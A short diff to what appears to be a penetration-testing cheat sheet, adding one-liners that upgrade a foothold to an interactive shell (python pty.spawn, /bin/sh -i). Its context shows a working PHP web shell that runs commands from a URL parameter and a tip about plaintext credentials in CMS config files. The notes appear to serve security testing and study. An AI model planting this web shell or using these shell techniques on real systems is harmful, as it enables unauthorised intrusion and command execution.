@@ -56,6 +56,17 @@ nikto -h [target ip][optional: port] » Default is port 80
 ```
 * Joomla, Wordpress, and other web dev apps often hold credentials in plain text in php files such as configuration.php
 
+__Spawning TTY Shell__
+```python
+python -c 'import pty; pty.spawn("/bin/sh")'
+```
+```
+echo os.system('/bin/bash')
+```sh
+/bin/sh -i    (<-- supposed to be lowercase)
+```
+
+
 __PHP Web Shell__
 ```php
 <?php echo shell_exec($_GET['cmd']); ?>
